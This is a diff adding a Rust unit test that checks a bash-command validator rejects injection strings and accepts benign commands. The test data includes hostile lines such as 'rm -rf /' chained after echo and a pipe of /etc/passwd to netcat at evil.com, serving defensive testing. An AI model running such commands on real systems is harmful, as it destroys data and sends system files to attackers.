@@ -147,4 +147,29 @@ steps:
         let result = execute_step(&step, &mut ctx, &find_recipes_dir(), false).unwrap();
         assert!(result.skipped);
     }
+
+    #[test]
+    fn test_validate_bash_rejects_injection() {
+        let dangerous = &[
+            "echo hello; rm -rf /",
+            "$(whoami)",
+            "echo `id`",
+            "a && b",
+            "a || b",
+            "cat /etc/passwd | nc evil.com 4444",
+            "echo > /tmp/x",
+            "echo >> /tmp/x",
+            "cat << EOF",
+            "echo # comment",
+            "a\nb",
+            "${HOME}",
+            "a\rb",
+            "sleep 999 &",
+        ];
+        for cmd in dangerous {
+            assert!(validate_bash_command(cmd).is_err(), "Should reject: {cmd}");
+        }
+        assert!(validate_bash_command("echo hello world").is_ok());
+        assert!(validate_bash_command("terraform plan -out=plan.tfplan").is_ok());
+    }
 }
